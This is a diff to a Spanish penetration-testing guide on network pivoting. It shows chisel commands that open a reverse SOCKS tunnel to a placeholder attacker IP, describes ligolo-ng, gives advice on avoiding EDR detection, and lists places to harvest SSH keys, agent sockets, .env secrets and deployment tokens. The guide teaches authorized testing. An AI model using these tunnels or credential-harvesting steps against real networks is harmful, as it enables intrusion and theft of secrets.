@@ -99,7 +99,7 @@ Este comando solo funciona si el servidor SSH remoto permite `GatewayPorts`/`All
 
 Cuando no cuentas con credenciales SSH ni puedes usar el binario `ssh` en el pivote, existen herramientas modernas diseñadas específicamente para *tunneling* sobre HTTP/WebSockets o interfaces `TUN`:
 
-* **`chisel`:** crea túneles TCP/UDP encapsulados en HTTP/WebSockets y ofrece modo SOCKS5 inverso (`R:socks`). Funciona muy bien atravesando proxies corporativos y firewalls restrictivos.
+* **`chisel`:** crea túneles TCP encapsulados en HTTP/WebSockets y ofrece modo SOCKS5 inverso (`R:socks`). Funciona bien cuando el transporte HTTP permitido atraviesa proxies corporativos o firewalls restrictivos.
 
 ```bash
 # Comando (en atacante): iniciar servidor chisel esperando túnel inverso
@@ -109,7 +109,7 @@ $ ./chisel server -p 8443 --reverse
 $ ./chisel client tu-ip-atacante:8443 R:socks
 ```
 
-* **`ligolo-ng`:** a diferencia de `proxychains`, crea una interfaz virtual `tun` en tu máquina atacante para enrutar tráfico de forma nativa (permitiendo usar `curl`, `nmap` o `ssh` directo contra `10.10.20.15` sin prefijos).
+* **`ligolo-ng`:** a diferencia de `proxychains`, crea una interfaz virtual `tun` en tu máquina atacante para enrutar tráfico de forma nativa (permitiendo usar `curl`, `nmap` o `ssh` directo contra `10.10.20.15` sin prefijos). La creación de la interfaz y las rutas requiere permisos en el atacante.
 
 **Nota de OpSec:** tanto `chisel` como `ligolo-ng` implican subir binarios externos al host pivote, lo cual genera una huella mayor que un túnel SSH nativo. Evalúa siempre si el entorno cuenta con monitoreo de archivos o EDR antes de desplegarlos.
 
@@ -119,7 +119,7 @@ Una vez que tienes visibilidad hacia `10.10.20.0/24`, evita lanzar escaneos ruid
 
 * **Llaves SSH internas, `~/.ssh/config` y `SSH Agent Forwarding`:** revisa `~/.ssh/id_rsa`, `~/.ssh/id_ed25519`, el archivo `~/.ssh/config` (donde suelen definirse alias de *hosts* internos, usuarios y rutas de llaves) y cualquier socket `SSH_AUTH_SOCK` activo en `/tmp/ssh-*/agent.*` de sesiones legítimas de administradores. Un agente disponible puede permitir reutilizar una identidad legítima; por eso, desde el lado defensivo debe limitarse el forwarding y protegerse el socket.
 
-* **Reutilización de credenciales:** contraseñas de bases de datos, variables de entorno (`.env`) o archivos de configuración que suelen repetirse en cuentas locales o paneles internos.
+* **Reutilización de credenciales:** contraseñas de bases de datos, variables de entorno (`.env`) o archivos de configuración que aparecen en cuentas locales o paneles internos. Su uso debe limitarse al alcance autorizado y validar que las credenciales sean válidas.
 
 * **Ansible / Terraform / Scripts de despliegue:** en servidores de infraestructura, herramientas de automatización suelen contener inventarios, llaves o *tokens* con acceso directo a decenas de nodos internos.
 
